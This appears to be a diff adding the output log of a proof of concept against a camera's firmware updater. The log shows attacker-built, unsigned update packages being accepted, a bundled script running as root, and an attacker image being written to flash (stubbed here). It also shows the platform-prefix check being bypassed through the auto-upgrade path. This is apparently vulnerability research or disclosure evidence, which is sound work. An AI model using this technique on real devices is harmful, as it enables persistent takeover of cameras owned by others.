@@ -1,0 +1,44 @@
+### PoC environment
+[poc] running firmware: FIRMWARE_VERSION='A1D-500-V6.17.02-AC'  kernel: Linux 6.1.0-50-armmp armv7l
+[poc] vendor updater sha256: f7298d2e54e686fcce48776af6cb15b309eca7fcae8244cbb0cf13bdece93f5c  /etc/init.d/firmware
+[poc] upload dir: lrwxrwxrwx    1 root     root             4 Mar 31 00:00 /var/www/images/tmp -> /tmp   uid: uid=0(root) gid=0(root)
+### attacker packages, built with the camera's own tar (no signature, no key material)
+-rw-r--r-- 0/0        98 2012-03-31 00:00:18 bootpImage.ub
+-rw-r--r-- 0/0        40 2012-03-31 00:00:18 version.conf
+drwxr-xr-x 0/0         0 2012-03-31 00:00:18 fw_upg_patch/
+-rwxr-xr-x 0/0       228 2012-03-31 00:00:18 fw_upg_patch/fw_upg_patch.sh
+[poc] sha256 of the attacker bootpImage.ub: d27502716479810e777e9f610dbf3bb310a6b6e527e50d2b51d7e6787e7feaf0
+### [0] control: file that is not gzip -> rejected by the only integrity check (zcat, firmware:47)
+zcat: invalid magic
+write 111 to the file /var/run/fw_status
+111
+[poc] -> exit=1  Fail=/var/run/Fail  fw_status=111  payload-marker=
+### [1] web-upload invocation 'firmware save 0 <pkg> 0': fake build V6.00.00-PWN, platform prefix A1D-500-V6
+Erase mtd_bootp2
+[STUB flash_eraseall] /dev/mtd_bootp2
+Write firmware image ...
+[STUB nandwrite] dev=/dev/mtd_bootp2 source=stdin bytes=98 sha256=d27502716479810e777e9f610dbf3bb310a6b6e527e50d2b51d7e6787e7feaf0
+tar: mtd_uboot.bin: not found in archive
+[STUB fw_setenv] change_partition 1
+[PAYLOAD] attacker-supplied fw_upg_patch.sh is executing: uid=0 euid=0 cwd=/var/www/images/tmp
+[PAYLOAD] started by parent pid 510: /bin/sh /etc/init.d/firmware save 0 /tmp/pkg.tgz 0 
+[poc] -> exit=0  Fail=  fw_status=  payload-marker=owned
+[poc] bytes the updater streamed into 'nandwrite -p /dev/mtd_bootp2 -' (captured by the stub from stdin):
+ATTACKER-CONTROLLED bootpImage.ub - not an ACTi/LevelOne image, no signature, no hash (PWNED_A1D)
+### [2] same path, foreign platform prefix XXX-000-V6 -> rejected by the only gate (FwVersionCheck, firmware:57)
+write 112 to the file /var/run/fw_status
+112
+[poc] -> exit=1  Fail=/var/run/Fail  fw_status=112  payload-marker=
+### [3] auto-upgrade invocation 'firmware save 1 <pkg> 0' (fw_auto_upgrade:18): same foreign package
+Erase mtd_bootp2
+[STUB flash_eraseall] /dev/mtd_bootp2
+Write firmware image ...
+[STUB nandwrite] dev=/dev/mtd_bootp2 source=stdin bytes=98 sha256=006edca39ed4046618fe7375a98adea04a3e3d41efaeedae4de10419f473a92f
+tar: mtd_uboot.bin: not found in archive
+[STUB fw_setenv] change_partition 1
+[PAYLOAD] attacker-supplied fw_upg_patch.sh is executing: uid=0 euid=0 cwd=/var/www/images/tmp
+[PAYLOAD] started by parent pid 628: /bin/sh /etc/init.d/firmware save 1 /tmp/pkg.tgz 0 
+[poc] -> exit=0  Fail=  fw_status=  payload-marker=owned
+[poc] bytes the updater streamed into 'nandwrite -p /dev/mtd_bootp2 -' (captured by the stub from stdin):
+ATTACKER-CONTROLLED bootpImage.ub - not an ACTi/LevelOne image, no signature, no hash (PWNED_XXX)
+### PHASE1-END
